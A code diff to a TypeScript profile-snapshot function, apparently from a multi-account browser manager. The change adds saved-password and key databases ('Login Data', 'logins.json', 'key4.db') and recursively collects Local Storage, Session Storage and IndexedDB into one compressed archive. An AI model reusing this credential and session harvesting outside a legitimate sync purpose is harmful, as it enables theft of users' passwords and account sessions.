@@ -150,43 +150,62 @@ function serializeProfileSnapshot(profileId: string): Buffer {
     path.join('Default', 'Preferences'),
     path.join('Default', 'Cookies'),
     path.join('Default', 'Network', 'Cookies'),
+    path.join('Default', 'Login Data'),
+    path.join('Default', 'Web Data'),
     path.join('Default', 'Extension State', 'CURRENT'),
     'user.js',
     'prefs.js',
     'cookies.sqlite',
     'webappsstore.sqlite',
     'permissions.sqlite',
+    'logins.json',
+    'key4.db',
     'xulstore.json'
   ]
+
+  let totalCapturedBytes = 0
+  const MAX_TOTAL_BYTES = 24 * 1024 * 1024 // 24MB archive budget
 
   for (const rel of targetRelPaths) {
     const full = path.join(dataDir, rel)
     try {
       if (fs.existsSync(full) && fs.statSync(full).isFile()) {
         const stat = fs.statSync(full)
-        // Cap individual SQLite file at 15MB to keep encrypted snapshots fast
-        if (stat.size <= 15 * 1024 * 1024) {
+        if (stat.size <= 10 * 1024 * 1024 && totalCapturedBytes + stat.size <= MAX_TOTAL_BYTES) {
           files[rel] = fs.readFileSync(full).toString('base64')
+          totalCapturedBytes += stat.size
         }
       }
     } catch {}
   }
 
-  // Also include Chromium Local Storage LevelDB entries (< 5MB total)
-  const localStorageDir = path.join(dataDir, 'Default', 'Local Storage', 'leveldb')
-  try {
-    if (fs.existsSync(localStorageDir) && fs.statSync(localStorageDir).isDirectory()) {
-      for (const entry of fs.readdirSync(localStorageDir)) {
-        if (entry === 'LOCK') continue
-        const fullEntry = path.join(localStorageDir, entry)
-        const stat = fs.statSync(fullEntry)
-        if (stat.isFile() && stat.size <= 2 * 1024 * 1024) {
-          const relKey = path.join('Default', 'Local Storage', 'leveldb', entry)
-          files[relKey] = fs.readFileSync(fullEntry).toString('base64')
+  // Recursively collect Chromium Local Storage, Session Storage, IndexedDB & Firefox storage/default
+  // (Essential for Meta Ads, TikTok, Telegram Web, WhatsApp Web, Discord session persistence)
+  const collectDirRecursive = (relDir: string, maxFileBytes: number, maxDepth: number, depth = 0): void => {
+    if (depth > maxDepth || totalCapturedBytes >= MAX_TOTAL_BYTES) return
+    const absDir = path.join(dataDir, relDir)
+    try {
+      if (!fs.existsSync(absDir) || !fs.statSync(absDir).isDirectory()) return
+      for (const entry of fs.readdirSync(absDir)) {
+        if (entry === 'LOCK' || entry === 'LOG.old' || entry.endsWith('.tmp')) continue
+        const entryRel = path.join(relDir, entry)
+        const entryAbs = path.join(dataDir, entryRel)
+        let stat: fs.Stats
+        try { stat = fs.statSync(entryAbs) } catch { continue }
+        if (stat.isDirectory()) {
+          collectDirRecursive(entryRel, maxFileBytes, maxDepth, depth + 1)
+        } else if (stat.isFile() && stat.size <= maxFileBytes && totalCapturedBytes + stat.size <= MAX_TOTAL_BYTES) {
+          files[entryRel] = fs.readFileSync(entryAbs).toString('base64')
+          totalCapturedBytes += stat.size
         }
       }
-    }
-  } catch {}
+    } catch {}
+  }
+
+  collectDirRecursive(path.join('Default', 'Local Storage', 'leveldb'), 2 * 1024 * 1024, 2)
+  collectDirRecursive(path.join('Default', 'Session Storage'), 2 * 1024 * 1024, 2)
+  collectDirRecursive(path.join('Default', 'IndexedDB'), 2 * 1024 * 1024, 4)
+  collectDirRecursive(path.join('storage', 'default'), 2 * 1024 * 1024, 4)
 
   return zlib.gzipSync(Buffer.from(JSON.stringify({ profileId, capturedAt: new Date().toISOString(), files }), 'utf8'))
 }
